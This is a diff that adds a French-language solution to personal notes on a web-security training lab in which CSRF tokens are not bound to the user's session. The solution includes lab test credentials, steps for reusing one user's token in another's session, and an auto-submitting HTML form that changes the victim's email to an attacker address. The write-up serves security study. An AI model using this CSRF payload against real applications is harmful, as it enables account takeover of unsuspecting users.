@@ -195,7 +195,22 @@ To solve the lab, use your exploit server to host an HTML page that uses a CSRF 
 You have two accounts on the application that you can use to help design your attack. The credentials are as follows:
 - `wiener:peter`
 - `carlos:montoya`
-
+#### Solution
+1. Login `wiener:peter`, puis `GET /my-account`. Extraire la valeur du champ csrf dans le formulaire change-email `(ex : T0Y3lt2gbZdkYnCOQl5YDRmgnyOLvqew).`
+2. Preuve du bypass (optionnel mais propre) : ouvrir une seconde session navigateur, login `carlos:montoya`, puis dans Repeater `POST /my-account/change-email` avec le cookie de carlos mais le token csrf de wiener. Attendu : `302`, email de carlos modifié.
+3. Exploit HTML à déposer sur l'exploit server :
+```http
+<html>
+  <body>
+    <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="pwned@attacker.net">
+      <input type="hidden" name="csrf" value="<token wiener>">
+    </form>
+    <script>document.forms[0].submit();</script>
+  </body>
+</html>
+```
+4. Exploit server : coller dans **responseBody**, **Store**, puis **Deliver exploit to victim**. Le bot admin charge la page, le navigateur envoie le POST avec le cookie admin et le token wiener. Serveur valide le token, serveur n'exige pas que le token appartienne à la session admin, email admin modifié.
 ## Mes notes
 - 
 
